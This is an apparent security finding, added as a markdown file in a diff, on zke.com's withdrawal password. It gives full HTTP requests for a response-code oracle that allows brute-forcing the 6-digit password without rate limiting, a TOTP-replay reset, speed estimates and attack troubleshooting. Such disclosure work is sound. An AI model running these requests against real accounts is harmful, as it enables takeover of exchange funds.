@@ -1,0 +1,71 @@
+# zke.com 资金密码闸门强度不足：6 位资金密码无频控可枚举 + 重置 TOTP 可重放
+
+## 0. 一句话判据
+资金密码（提现/划转第二道闸门）是 **6 位数字**且校验接口无失败计数/限速：
+`confirm_order` 用 **2000（密码错）/ 2029（密码对，订单不存在）** 做 oracle，可高速枚举；
+同时资金密码重置只要求 `会话 token + Google TOTP`（不需要旧资金密码），且**同一个 TOTP 码可重复成功重置**。
+
+## 1. 前置条件
+- 一个**已完成 2FA 激活**的会话 `exchange-token`（login_in 后还要 confirm_login 提交 TOTP，否则一切业务接口 10002）。
+- 该账号已绑定 Google 2FA；资金密码可先用 reset 端点自行设置。
+- 直连（本机有代理/TUN 时 `--noproxy '*'` / requests `trust_env=False`），串行起步、确认无锁后再并发。
+- 只用自建账号测试，不要对他人的资金密码喷。
+
+## 2. 资金密码重置（写入落地 + TOTP 重放）
+```http
+POST /fe-ex-api/encrypt/v4/capital_password/reset HTTP/2
+Host: www.zke.com
+exchange-token: <有效会话>
+Content-Type: application/json
+
+{"newCapitalPwd":"<base64(RSA_PKCS1v15(newPwd))>","googleCode":"<当前 TOTP>"}
+```
+```json
+200 {"code":"0","msg":"Success"}
+```
+判据：
+- 成功后 `user_info.isCapitalPwordSet` 0→1（说明真的落库）；
+- 用**旧值**再重置 → `{"code":"10095","msg":"New password cannot be the same as old password"}`（服务端确有比对）；
+- **同一个 TOTP 连续提交 3 次、每次换新密码 → 3 次全 `code:"0"`**，因此 TOTP 无一次性消费/重放保护；
+- TOTP 容差：`t±30s` 的码仍被接受，`t±60s/±90s` → `{"code":"10010","The google code is invalid"}`；空串 10010、字段缺失 10020。
+
+## 3. 资金密码 oracle（6 位可枚举）
+```http
+POST /fe-otc-api/encrypt/otc/confirm_order HTTP/2
+Host: www.zke.com
+exchange-token: <同上>
+Content-Type: application/json
+
+{"sequence":1,"capitalPword":"<base64(RSA_PKCS1v15(候选6位))>"}
+```
+| 回显 | 含义 |
+|---|---|
+| `{"code":2029,"msg":"Order information does not exist"}` | **密码正确**（密码校验先于订单存在性检查） |
+| `{"code":2000,"msg":"Capital password error"}` | 密码错误 |
+| `{"code":10002,"msg":"User is not logged in"}` | token 未激活/失效 |
+
+注意：OTC 下单类接口（`sell_order_save` / `buy_order_save`）在密码校验**之前**就返回 `{"code":2086,"please up your auth level"}`，所以 `confirm_order` 是唯一稳定的资金密码校验点。
+
+## 4. 无频控实测（判据成立的关键）
+- 20 次顺序错密码：20/20 `code 2000`（306–488ms/次）；
+- 再 50 次顺序：50/50 `code 2000`，无锁定；
+- 20 并发：1.09s 完成（**~18 req/s**），全 2000；
+- 每轮结束后正确密码仍返回 2029 → 未触发任何惩罚/延迟；
+- 匿名或随机 token → 10002。
+
+## 5. 影响估算与边界
+- 6 位数字空间 10^6；单连接 ~18 req/s 时约 15 小时跑满，并发/多出口可线性缩短；命中即得到可用于提现/划转的第二道密码。
+- 重置侧：拿到一个有效 TOTP（肩窥/木马/日志/上一次请求）即可在窗口内**反复改写**资金密码，不需要旧密码。
+- 未闭环（勿过度声称）：67 次错 TOTP 后原 token 变 10002（无法区分「错误 2FA 吊销」还是「自然过期」）；重新登录被 Turnstile(error 300010) 拦住。
+
+## 6. 失败时的常见原因
+- 全部 10002：token 只是 login_in 前置态，没走 `confirm_login` 完成 TOTP。
+- 全部 2086：打到了 OTC 下单保存接口，换 `confirm_order`。
+- 10095：新密码与旧密码相同，换一个。
+- 10010：TOTP 超出 ±30s 窗口，或 googleCode 传空。
+- 请求体不是加密态：`capitalPword` 必须 RSA 公钥加密后 base64，明文会被当错误密码（2000）。
+
+## 7. 溯源
+- task#11 / finding_id=156（verdict=verified，status=confirmed）。
+- 2026-11-18 约 01:50–02:10 UTC，ARTEX 平台 Linux 环境 python3 requests 经平台记录代理访问 https://www.zke.com（Cloudflare 通路）；脚本与原始响应 `/opt/artex/data/tasks/11/i2179/`（r1.py、p1.py–p11.py、freq20.json、freq50.json、totp20.json、totp50.json）。
+- 测试密码为自建账号一次性 canary 值，已脱敏。
